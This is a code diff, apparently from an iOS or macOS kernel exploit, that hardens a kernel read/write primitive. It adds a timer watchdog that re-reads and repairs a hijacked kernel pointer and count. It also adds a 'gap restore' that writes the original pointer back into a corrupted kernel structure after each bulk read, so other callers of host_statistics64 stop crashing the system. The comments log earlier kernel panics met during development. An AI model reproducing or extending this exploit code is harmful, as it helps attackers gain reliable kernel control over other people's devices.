@@ -34,6 +34,12 @@ static const NSTimeInterval kRetargetSettleBudgetSeconds = 0.5;
 // A keep-alive ping every 15 s on the exact path (synchronous store,
 // transport-locked) keeps the carrier awake so the flush never fires.
 static const NSTimeInterval kKeepAlivePingIntervalSeconds = 15.0;
+// The late carrier store can land any time between reads; the frozen entry
+// makes every third-party host_statistics64(3,>=4) copy from entry+0x18, so
+// damage must be caught within one poll cycle. A dispatch source on a global
+// user-initiated queue (sources spawn nothing -- unlike the utility-queue
+// block panic #8 proved never gets scheduled under memory pressure).
+static const NSTimeInterval kWatchdogIntervalSeconds = 2.0;
 static const uint64_t kBulkSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 #if !KRW_SETUP_ONLY
@@ -133,6 +139,8 @@ static NSData *BulkHostStatisticsCacheCopy(
                  error:(NSError **)error;
 - (void)startKeepAlivePing;
 - (void)stopKeepAlivePing;
+- (void)startWatchdog;
+- (void)stopWatchdog;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
 #if !KRW_SETUP_ONLY
@@ -477,6 +485,9 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // idle gap: the held final mapped store flushes ~38 s after the last
     // carrier load (panic #7: socket-inspect +39 s).
     [self startKeepAlivePing];
+    // 2 s watchdog: the late store can land between reads; the gap restore
+    // keeps the gap safe, the watchdog catches damage within one poll.
+    [self startWatchdog];
     return YES;
 }
 
@@ -670,6 +681,56 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     if (_bulk.keepAliveSource) {
         dispatch_source_cancel(_bulk.keepAliveSource);
         _bulk.keepAliveSource = NULL;
+    }
+}
+
+// 2 s watchdog: re-read the ack window and repair data+count on mismatch.
+// Logs every tick so the log shows exactly when the damage lands. The repair
+// serializes against reads through the transport lock; a repair racing a
+// fresh retarget is self-healing (the next confirm re-repairs).
+- (void)startWatchdog {
+    if (_bulk.watchdogSource) return;
+    dispatch_source_t source = dispatch_source_create(
+        DISPATCH_SOURCE_TYPE_TIMER, 0, 0,
+        dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0));
+    _bulk.watchdogSource = source;
+    const uint64_t interval =
+        (uint64_t)(kWatchdogIntervalSeconds * NSEC_PER_SEC);
+    dispatch_source_set_timer(source,
+        dispatch_time(DISPATCH_TIME_NOW, (int64_t)interval), interval,
+        100 * NSEC_PER_MSEC);
+    __weak typeof(self) weakSelf = self;
+    dispatch_source_set_event_handler(source, ^{
+        __strong typeof(weakSelf) self = weakSelf;
+        if (!self || !self->_bulk.active) return;
+        NSData *snap = [self copyBulkReadAcknowledgedWindowWithError:NULL];
+        if (!snap) return;
+        uint64_t observed = 0;
+        uint32_t observedCount = 0;
+        memcpy(&observed, snap.bytes, sizeof(observed));
+        memcpy(&observedCount, (const uint8_t *)snap.bytes + 8,
+               sizeof(observedCount));
+        if (observed == self->_bulk.currentData &&
+            observedCount == (uint32_t)self->_target.bulkReadCount) {
+            [self emit:@"KBULK WATCHDOG ok"];
+            return;
+        }
+        [self emit:[NSString stringWithFormat:
+            @"KBULK WATCHDOG repair observed=%@ count=%u expected=%@ count=%lu",
+            KRWHex64(observed), observedCount,
+            KRWHex64(self->_bulk.currentData),
+            (unsigned long)self->_target.bulkReadCount]];
+        [self repairBulkReadPointer:self->_bulk.currentData
+                              count:(uint32_t)self->_target.bulkReadCount
+                              error:NULL];
+    });
+    dispatch_resume(source);
+}
+
+- (void)stopWatchdog {
+    if (_bulk.watchdogSource) {
+        dispatch_source_cancel(_bulk.watchdogSource);
+        _bulk.watchdogSource = NULL;
     }
 }
 
@@ -906,6 +967,24 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         cursor += amount;
         remaining -= amount;
     }
+
+    // Gap restore: the late 16-byte carrier store smears +0x18 with a zone
+    // pointer at some point after a retarget load, and the frozen entry makes
+    // every third-party host_statistics64(3,>=4) copy from it. Putting the
+    // safe static originalData back after each read leaves the between-reads
+    // gap holding a valid pointer (third parties copy harmless garbage
+    // instead of faulting); the next read's retarget overwrites it again.
+    // The exact path's store is synchronous (the ack redirect uses it), so
+    // the restore carries no late store of its own. Observed-write baseline
+    // reads skip it: their range check needs currentData untouched.
+    if (!_bulk.skipGapRestore && _bulk.currentData != _bulk.originalData) {
+        NSError *restoreError = nil;
+        if ([self write64ExactAtAddress:_bulk.control + 0x18
+                                  value:_bulk.originalData
+                                  error:&restoreError]) {
+            _bulk.currentData = _bulk.originalData;
+        }
+    }
     return YES;
 }
 
@@ -1001,8 +1080,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     }
 
     uint64_t baseline = 0;
-    if (![self bulkReadAtAddress:address output:&baseline
-                            size:sizeof(baseline) error:error]) {
+    _bulk.skipGapRestore = YES;
+    BOOL baselineRead = [self bulkReadAtAddress:address output:&baseline
+                                           size:sizeof(baseline) error:error];
+    _bulk.skipGapRestore = NO;
+    if (!baselineRead) {
         return NO;
     }
     if (baseline == value) return YES;
@@ -1220,6 +1302,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
 - (BOOL)endBulkReadSessionWithError:(NSError **)error {
     if (!_bulk.active) return YES;
     [self stopKeepAlivePing];
+    [self stopWatchdog];
 
     if (!_bulk.ackReady) {
         // A begin that failed before the acknowledgement cache was ready
